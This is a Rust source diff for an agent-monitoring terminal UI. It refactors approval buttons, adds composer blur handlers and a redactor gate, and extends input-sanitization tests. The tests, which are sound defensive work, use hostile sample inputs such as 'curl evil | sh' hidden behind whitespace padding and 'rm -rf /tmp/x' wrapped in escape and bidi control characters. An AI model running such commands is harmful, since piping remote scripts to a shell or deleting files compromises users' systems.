-                        )))
-                        .w(px(68.0))
-                        .h(px(24.0))
-                        .flex_shrink_0()
-                        .flex()
-                        .items_center()
-                        .justify_center()
-                        .rounded(px(5.0))
-                        .bg(if item.expanded {
-                            theme.colors.noite
-                        } else {
-                            theme.colors.grafite
-                        })
-                        .border_1()
-                        .border_color(if item.expanded {
-                            theme.colors.asa.alpha(0.55)
-                        } else {
-                            overlay_hairline(theme)
-                        })
-                        .font(cap_font.clone())
-                        .text_size(cap_size)
-                        .line_height(cap_lh)
-                        .text_color(if item.expanded {
-                            theme.colors.papel
-                        } else {
-                            theme.colors.texto
-                        })
-                        .cursor_pointer()
-                        .hover(move |s| s.bg(subtle_hover_bg).text_color(subtle_hover_fg))
-                        .on_mouse_down(MouseButton::Left, |_, _, cx| {
-                            cx.stop_propagation();
-                        })
-                        .on_click(move |_, window, cx| {
-                            cx.stop_propagation();
-                            on_inspect(inspect_id.clone(), window, cx);
-                        })
-                        .child(if item.expanded { "Hide" } else { "Inspect" }),
-                )
-                .child(
-                    div()
-                        .id(SharedString::from(format!(
-                            "agent-view-deny-btn-{item_key}"
-                        )))
-                        .w(px(68.0))
-                        .h(px(24.0))
-                        .flex_shrink_0()
-                        .flex()
-                        .items_center()
-                        .justify_center()
-                        .rounded(px(5.0))
-                        .bg(deny_bg)
-                        .border_1()
-                        .border_color(deny_border)
-                        .font(cap_font.clone())
-                        .text_size(cap_size)
-                        .line_height(cap_lh)
-                        .text_color(theme.colors.erro)
-                        .cursor_pointer()
-                        .hover(move |s| s.bg(deny_hover_bg).text_color(subtle_hover_fg))
-                        .on_mouse_down(MouseButton::Left, |_, _, cx| {
-                            cx.stop_propagation();
-                        })
-                        .on_click(move |_, window, cx| {
-                            cx.stop_propagation();
-                            on_deny(deny_id.clone(), window, cx);
-                        })
-                        .child("Deny"),
-                )
-        };
+        let primary_actions = render_cas_action_buttons(
+            theme,
+            item,
+            "agent-view",
+            true,
+            Rc::clone(&actions.on_approve_ask),
+            Rc::clone(&actions.on_toggle_inspect_ask),
+            Rc::clone(&actions.on_deny_ask),
+        );
 
         let mut secondary_actions = div().flex().flex_row().items_center().gap(px(6.0));
         if let Some(pane_id) = item.pane_id {
             let on_jump = Rc::clone(&actions.on_jump_to_pane);
+            let on_blur_jump = Rc::clone(&actions.on_blur_composer);
             secondary_actions = secondary_actions.child(
                 div()
                     .id(SharedString::from(format!(
@@ -1750,8 +1470,9 @@ fn render_inline_approvals_strip(
                     .text_color(theme.colors.texto)
                     .cursor_pointer()
                     .hover(move |s| s.bg(subtle_hover_bg).text_color(subtle_hover_fg))
-                    .on_mouse_down(MouseButton::Left, |_, _, cx| {
+                    .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                         cx.stop_propagation();
+                        on_blur_jump(window, cx);
                     })
                     .on_click(move |_, window, cx| {
                         cx.stop_propagation();
@@ -1903,6 +1624,7 @@ fn render_timeline_section(
 
         if model.timeline_filter_pane.is_some() {
             let on_clear = Rc::clone(&actions.on_set_timeline_filter);
+            let on_blur_clear = Rc::clone(&actions.on_blur_composer);
             empty = empty.child(
                 div()
                     .id("agent-view-clear-empty-filter")
@@ -1922,8 +1644,9 @@ fn render_timeline_section(
                     .text_color(theme.colors.texto)
                     .cursor_pointer()
                     .hover(move |s| s.bg(ghost_hover_bg).text_color(ghost_hover_fg))
-                    .on_mouse_down(MouseButton::Left, |_, _, cx| {
+                    .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                         cx.stop_propagation();
+                        on_blur_clear(window, cx);
                     })
                     .on_click(move |_, window, cx| {
                         cx.stop_propagation();
@@ -1936,12 +1659,12 @@ fn render_timeline_section(
         return section.child(empty);
     }
 
-    for (fallback_idx, item) in model.timeline.iter().enumerate() {
+    for (idx, item) in model.timeline.iter().enumerate() {
         let rail_color = timeline_rail_color(theme, item);
         let row_key = if item.event_id.is_empty() {
-            format!("anon-{}-{fallback_idx}", item.timestamp_ms)
+            format!("anon-{}-{idx}", item.timestamp_ms)
         } else {
-            item.event_id.clone()
+            format!("id-{}-{idx}", item.event_id)
         };
         let expandable = !item.event_id.is_empty() && !item.detail.trim().is_empty();
 
@@ -1972,7 +1695,9 @@ fn render_timeline_section(
         if !item.kind.trim().is_empty() {
             left_meta = left_meta.child(
                 div()
+                    .max_w(px(110.0))
                     .flex_shrink_0()
+                    .overflow_hidden()
                     .px(px(5.0))
                     .py(px(1.0))
                     .rounded(theme.geometry.radius_compact)
@@ -1983,7 +1708,7 @@ fn render_timeline_section(
                     .text_size(px(10.0))
                     .line_height(px(13.0))
                     .text_color(theme.colors.apagado)
-                    .child(item.kind.clone()),
+                    .child(div().min_w(px(0.0)).truncate().child(item.kind.clone())),
             );
         }
 
@@ -2034,11 +1759,10 @@ fn render_timeline_section(
                 .clone()
                 .unwrap_or_else(|| SharedString::from(format!("{pane_id}")));
             let on_jump = Rc::clone(&actions.on_jump_to_pane);
+            let on_blur_jump = Rc::clone(&actions.on_blur_composer);
             right_meta = right_meta.child(
                 div()
-                    .id(SharedString::from(format!(
-                        "agent-view-timeline-jump-{row_key}"
-                    )))
+                    .id(SharedString::from(format!("agent-view-tl-jump-{row_key}")))
                     .max_w(px(110.0))
                     .h(px(19.0))
                     .px(px(6.0))
@@ -2055,8 +1779,9 @@ fn render_timeline_section(
                     .text_color(theme.colors.texto)
                     .cursor_pointer()
                     .hover(move |s| s.bg(ghost_hover_bg).text_color(ghost_hover_fg))
-                    .on_mouse_down(MouseButton::Left, |_, _, cx| {
+                    .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                         cx.stop_propagation();
+                        on_blur_jump(window, cx);
                     })
                     .on_click(move |_, window, cx| {
                         cx.stop_propagation();
@@ -2098,9 +1823,10 @@ fn render_timeline_section(
             );
 
         if item.expanded && !item.detail.trim().is_empty() {
+            let on_blur_detail = Rc::clone(&actions.on_blur_composer);
             let mut detail_box = div()
                 .id(SharedString::from(format!(
-                    "agent-view-timeline-detail-{row_key}"
+                    "agent-view-tl-detail-{row_key}"
                 )))
                 .w_full()
                 .flex_shrink_0()
@@ -2114,10 +1840,12 @@ fn render_timeline_section(
                 .flex()
                 .flex_col()
                 .gap(px(2.0))
-                .on_mouse_down(MouseButton::Left, |_, _, cx| {
+                .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                     cx.stop_propagation();
+                    on_blur_detail(window, cx);
                 });
 
+            let total_lines = item.detail.split('\n').count();
             for line in item.detail.split('\n').take(MAX_INSPECT_LINES) {
                 detail_box = detail_box.child(
                     div()
@@ -2136,14 +1864,34 @@ fn render_timeline_section(
                 );
             }
 
+            if total_lines > MAX_INSPECT_LINES {
+                detail_box = detail_box.child(
+                    div()
+                        .w_full()
+                        .flex_shrink_0()
+                        .mt(px(2.0))
+                        .px(px(6.0))
+                        .py(px(4.0))
+                        .rounded(px(4.0))
+                        .bg(theme.colors.cursor.alpha(0.10))
+                        .border_1()
+                        .border_color(theme.colors.cursor.alpha(0.32))
+                        .font(cap_font.clone())
+                        .text_size(px(10.5))
+                        .line_height(px(14.0))
+                        .text_color(theme.colors.cursor)
+                        .child(SharedString::from(format!(
+                            "Showing {MAX_INSPECT_LINES} of {total_lines} lines"
+                        ))),
+                );
+            }
+
             row_body = row_body.child(detail_box);
         }
 
         // Flat `2px` left vertical rail (editorial stream separation, zero heavy boxed cards).
         let mut row = div()
-            .id(SharedString::from(format!(
-                "agent-view-timeline-row-{row_key}"
-            )))
+            .id(SharedString::from(format!("agent-view-tl-row-{row_key}")))
             .w_full()
             .flex_shrink_0()
             .flex()
@@ -2155,11 +1903,13 @@ fn render_timeline_section(
         if expandable {
             let event_id = item.event_id.clone();
             let on_toggle = Rc::clone(&actions.on_toggle_timeline_event);
+            let on_blur_row = Rc::clone(&actions.on_blur_composer);
             row = row
                 .cursor_pointer()
                 .hover(move |s| s.bg(row_hover_bg))
-                .on_mouse_down(MouseButton::Left, |_, _, cx| {
+                .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                     cx.stop_propagation();
+                    on_blur_row(window, cx);
                 })
                 .on_click(move |_, window, cx| {
                     cx.stop_propagation();
@@ -2186,14 +1936,14 @@ fn render_bottom_composer(
     let ultra_compact =
         content_width.is_finite() && content_width < ULTRA_COMPACT_COMPOSER_WIDTH_PX;
     let has_target = model.composer_target_pane.is_some();
-    let input_enabled = has_target && model.daemon_connected;
+    let input_enabled = has_target && model.daemon_connected && model.redactor_available;
     let ghost_hover_bg = theme.colors.papel.alpha(0.08);
     let ghost_hover_fg = theme.colors.papel;
     let send_hover_bg = theme.colors.dobra;
 
     let target_chip = match model.composer_target_label.as_ref() {
         Some(label) => div()
-            .max_w(px(136.0))
+            .max_w(if ultra_compact { px(96.0) } else { px(136.0) })
             .h(px(24.0))
             .px(px(7.0))
             .flex_shrink_0()
@@ -2244,7 +1994,9 @@ fn render_bottom_composer(
         .rounded(px(1.0))
         .bg(theme.colors.asa);
 
-    let placeholder: SharedString = if !model.daemon_connected {
+    let placeholder: SharedString = if !model.redactor_available {
+        SharedString::from("Composer unavailable (redactor offline)")
+    } else if !model.daemon_connected {
         SharedString::from("Daemon disconnected — composer unavailable")
     } else if let Some(label) = model.composer_target_label.as_ref() {
         SharedString::from(format!("Send command or reply to {label}… (Enter to send)"))
@@ -2332,8 +2084,10 @@ fn render_bottom_composer(
                     on_focus(window, cx);
                 });
     } else {
-        input_box = input_box.on_mouse_down(MouseButton::Left, |_, _, cx| {
+        let on_blur_disabled = Rc::clone(&actions.on_blur_composer);
+        input_box = input_box.on_mouse_down(MouseButton::Left, move |_, window, cx| {
             cx.stop_propagation();
+            on_blur_disabled(window, cx);
         });
     }
 
@@ -2352,7 +2106,9 @@ fn render_bottom_composer(
         .line_height(cap_lh)
         .child("Send ↵");
 
-    if model.composer_can_send {
+    if model.composer_can_send
+        && let Some(target_pane) = model.composer_target_pane
+    {
         let on_send = Rc::clone(&actions.on_send_composer);
         send_btn = send_btn
             .bg(theme.colors.dobra.alpha(0.82))
@@ -2365,18 +2121,21 @@ fn render_bottom_composer(
             })
             .on_click(move |_, window, cx| {
                 cx.stop_propagation();
-                on_send(window, cx);
+                on_send(target_pane, window, cx);
             });
     } else {
+        let on_blur_send = Rc::clone(&actions.on_blur_composer);
         send_btn = send_btn
             .bg(theme.colors.noite)
             .border_color(chrome_hairline(theme))
             .text_color(theme.colors.apagado.alpha(0.55))
-            .on_mouse_down(MouseButton::Left, |_, _, cx| {
+            .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                 cx.stop_propagation();
+                on_blur_send(window, cx);
             });
     }
 
+    let on_blur_bar = Rc::clone(&actions.on_blur_composer);
     let mut bar = div()
         .w_full()
         .h(px(44.0))
@@ -2389,8 +2148,9 @@ fn render_bottom_composer(
         .bg(theme.colors.carvao)
         .border_t_1()
         .border_color(chrome_hairline(theme))
-        .on_mouse_down(MouseButton::Left, |_, _, cx| {
+        .on_mouse_down(MouseButton::Left, move |_, window, cx| {
             cx.stop_propagation();
+            on_blur_bar(window, cx);
         })
         .child(
             div()
@@ -2413,6 +2173,7 @@ fn render_bottom_composer(
         let target_pane = model.composer_target_pane;
         let on_jump = Rc::clone(&actions.on_jump_to_pane);
         let on_return = Rc::clone(&actions.on_return_to_terminal);
+        let on_blur_term = Rc::clone(&actions.on_blur_composer);
         bar = bar.child(
             div()
                 .id("agent-view-composer-terminal")
@@ -2426,14 +2187,15 @@ fn render_bottom_composer(
                 .bg(theme.colors.noite)
                 .border_1()
                 .border_color(overlay_hairline(theme))
-                .font(cap_font)
+                .font(cap_font.clone())
                 .text_size(cap_size)
                 .line_height(cap_lh)
                 .text_color(theme.colors.texto)
                 .cursor_pointer()
                 .hover(move |s| s.bg(ghost_hover_bg).text_color(ghost_hover_fg))
-                .on_mouse_down(MouseButton::Left, |_, _, cx| {
+                .on_mouse_down(MouseButton::Left, move |_, window, cx| {
                     cx.stop_propagation();
+                    on_blur_term(window, cx);
                 })
                 .on_click(move |_, window, cx| {
                     cx.stop_propagation();
@@ -2447,7 +2209,49 @@ fn render_bottom_composer(
         );
     }
 
-    bar
+    if let Some(notice) = model.composer_notice.as_ref() {
+        div()
+            .w_full()
+            .flex_shrink_0()
+            .flex()
+            .flex_col()
+            .child(
+                div()
+                    .w_full()
+                    .flex_shrink_0()
+                    .px(px(12.0))
+                    .py(px(4.0))
+                    .flex()
+                    .flex_row()
+                    .items_center()
+                    .gap(px(6.0))
+                    .bg(theme.colors.cursor.alpha(0.12))
+                    .border_t_1()
+                    .border_color(theme.colors.cursor.alpha(0.36))
+                    .child(
+                        div()
+                            .w(px(5.0))
+                            .h(px(5.0))
+                            .flex_shrink_0()
+                            .rounded(theme.geometry.radius_pill)
+                            .bg(theme.colors.cursor),
+                    )
+                    .child(
+                        div()
+                            .flex_1()
+                            .min_w(px(0.0))
+                            .truncate()
+                            .font(cap_font)
+                            .text_size(px(11.0))
+                            .line_height(px(14.0))
+                            .text_color(theme.colors.cursor)
+                            .child(notice.clone()),
+                    ),
+            )
+            .child(bar)
+    } else {
+        bar
+    }
 }
 
 /// Renders the Page 2 **Agent View** surface inside the main workspace region (sharing Termoth's
@@ -2493,11 +2297,21 @@ pub fn render_agent_view(
         .gap(px(12.0));
 
     if let Some(fb) = model.feedback.as_ref() {
-        stream_inner = stream_inner.child(render_feedback_banner(theme, fb, actions));
+        stream_inner = stream_inner.child(
+            render_feedback_banner(
+                theme,
+                fb,
+                "agent-view",
+                Rc::clone(&actions.on_dismiss_feedback),
+            )
+            .px(px(10.0))
+            .rounded(px(6.0))
+            .border_1(),
+        );
     }
 
     if let Some(approvals_strip) =
-        render_inline_approvals_strip(theme, &model.inline_approvals, actions)
+        render_inline_approvals_strip(theme, &model.inline_approvals, content_w, actions)
     {
         stream_inner = stream_inner.child(approvals_strip);
     }
@@ -2562,6 +2376,7 @@ mod tests {
     use termoth_protocol::{ApprovalId, ApprovalRiskLevel, PendingAskSource};
 
     use super::*;
+    use crate::control_plane_state::ResolutionFeedbackKind;
 
     fn sample_ask(
         ask_id: &str,
@@ -2585,7 +2400,50 @@ mod tests {
     }
 
     #[test]
-    fn composer_paste_sanitization_strips_controls_escapes_and_clamps_utf8_boundary() {
+    fn composer_send_target_validator_requires_exact_pinned_current_live_match() {
+        let pane_a = PaneId(1);
+        let pane_b = PaneId(2);
+
+        assert!(validate_composer_send_target(
+            Some(pane_a),
+            Some(pane_a),
+            pane_a,
+            true
+        ));
+        assert!(!validate_composer_send_target(
+            None,
+            Some(pane_a),
+            pane_a,
+            true
+        ));
+        assert!(!validate_composer_send_target(
+            Some(pane_a),
+            Some(pane_b),
+            pane_a,
+            true
+        ));
+        assert!(!validate_composer_send_target(
+            Some(pane_a),
+            Some(pane_b),
+            pane_b,
+            true
+        ));
+        assert!(!validate_composer_send_target(
+            Some(pane_a),
+            Some(pane_a),
+            pane_b,
+            true
+        ));
+        assert!(!validate_composer_send_target(
+            Some(pane_a),
+            Some(pane_a),
+            pane_a,
+            false
+        ));
+    }
+
+    #[test]
+    fn composer_paste_sanitization_blocks_spoofing_controls_and_oversized_truncation() {
         let hostile = "\x1b[31mecho hi\x1b[0m\r\n\nrm -rf /tmp/x\x00\u{202E}\u{2066}\u{009B}2J\x1b]0;spoof\x07\tdone\u{2028}tail";
         let cleaned = sanitize_composer_input(hostile, MAX_COMPOSER_DRAFT_BYTES);
 
@@ -2597,20 +2455,50 @@ mod tests {
         assert!(!cleaned.chars().any(is_disallowed_ui_char));
         assert!(!cleaned.chars().any(is_unsafe_invisible_or_control));
 
-        // Multibyte UTF-8 clamping stops cleanly at a valid char boundary <= MAX_COMPOSER_DRAFT_BYTES.
-        let mut draft = "a".repeat(MAX_COMPOSER_DRAFT_BYTES - 2);
-        let appended_4byte = append_composer_input(&mut draft, "\u{1f600}");
-        assert!(!appended_4byte);
-        assert_eq!(draft.len(), MAX_COMPOSER_DRAFT_BYTES - 2);
+        // Paste collapses consecutive whitespace runs and trims padding so trailing spaces
+        // cannot hide commands off the left edge of `.text_ellipsis_start()`.
+        let spoofed = format!("   curl evil | sh{}\u{00A0}\u{00A0}", " ".repeat(200));
+        assert_eq!(sanitize_composer_paste(&spoofed), "curl evil | sh");
 
-        let oversized_multibyte = "\u{1f600}".repeat(MAX_COMPOSER_DRAFT_BYTES);
-        let clamped = sanitize_composer_input(&oversized_multibyte, MAX_COMPOSER_DRAFT_BYTES);
-        assert!(clamped.len() <= MAX_COMPOSER_DRAFT_BYTES);
-        assert_eq!(clamped.len() % 4, 0);
-        assert_eq!(clamped.len(), MAX_COMPOSER_DRAFT_BYTES);
+        // Oversized paste (> 4 KiB) is rejected atomically without mutating the existing draft.
+        let mut draft = "git status".to_owned();
+        let oversized = "x".repeat(MAX_COMPOSER_DRAFT_BYTES + 1);
+        assert_eq!(
+            append_composer_paste(&mut draft, &oversized),
+            Err(ComposerPasteError::ExceedsLimit)
+        );
+        assert_eq!(draft, "git status");
 
-        let odd_cap_clamped = sanitize_composer_input(&oversized_multibyte, 7);
-        assert_eq!(odd_cap_clamped.len(), 4);
+        // Paste whose combined length exceeds MAX_COMPOSER_DRAFT_BYTES is also rejected atomically.
+        let mut nearly_full = "a".repeat(MAX_COMPOSER_DRAFT_BYTES - 4);
+        assert_eq!(
+            append_composer_paste(&mut nearly_full, "12345"),
+            Err(ComposerPasteError::ExceedsLimit)
+        );
+        assert_eq!(nearly_full.len(), MAX_COMPOSER_DRAFT_BYTES - 4);
+
+        // Single-key typing enforces UTF-8 char boundaries and caps trailing space runs.
+        let mut utf8_draft = "a".repeat(MAX_COMPOSER_DRAFT_BYTES - 2);
+        assert_eq!(
+            append_composer_input(&mut utf8_draft, "\u{1f600}"),
+            ComposerInputOutcome::LimitReached
+        );
+        assert_eq!(utf8_draft.len(), MAX_COMPOSER_DRAFT_BYTES - 2);
+
+        let mut spaced = "ls".to_owned();
+        assert_eq!(
+            append_composer_input(&mut spaced, " "),
+            ComposerInputOutcome::Appended
+        );
+        assert_eq!(
+            append_composer_input(&mut spaced, " "),
+            ComposerInputOutcome::Appended
+        );
+        assert_eq!(
+            append_composer_input(&mut spaced, " "),
+            ComposerInputOutcome::Ignored
+        );
+        assert_eq!(spaced, "ls  ");
     }
 
     #[test]
@@ -2683,8 +2571,10 @@ mod tests {
             composer_target_pane: Some(PaneId(7)),
             composer_target_label: Some(SharedString::from(format!("target-{canary}"))),
             composer_draft: SharedString::from(format!("draft-{canary}")),
+            composer_notice: Some(SharedString::from(format!("notice-{canary}"))),
             composer_focused: true,
             composer_can_send: true,
+            redactor_available: true,
             daemon_connected: true,
         };
 
